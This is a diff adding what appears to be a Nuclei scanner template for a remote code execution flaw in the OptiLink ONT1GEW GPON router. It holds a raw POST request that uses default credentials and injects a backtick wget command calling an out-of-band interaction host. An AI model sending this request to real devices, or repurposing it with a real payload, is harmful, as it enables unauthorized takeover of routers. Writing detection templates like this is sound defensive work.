@@ -1,0 +1,40 @@
+id: optilink-ont1gew-gpon-rce
+info:
+  name: OptiLink ONT1GEW GPON Remote Code Execution
+  severity: critical
+  tags:
+  - optiLink
+  - rce
+  - oast
+  - mirai
+  - packetstorm
+  - vuln
+requests:
+- raw:
+  - 'POST /boaform/admin/formTracert HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Origin: {{BaseURL}}
+
+    Referer: {{BaseURL}}/diag_ping_admin_en.asp
+
+    User: e8c
+
+    Password: e8c
+
+
+    target_addr="1.1.1.1+`wget+http%3A%2F%2F{{interactsh-url}}%2F`"&waninf=127.0.0.1"
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
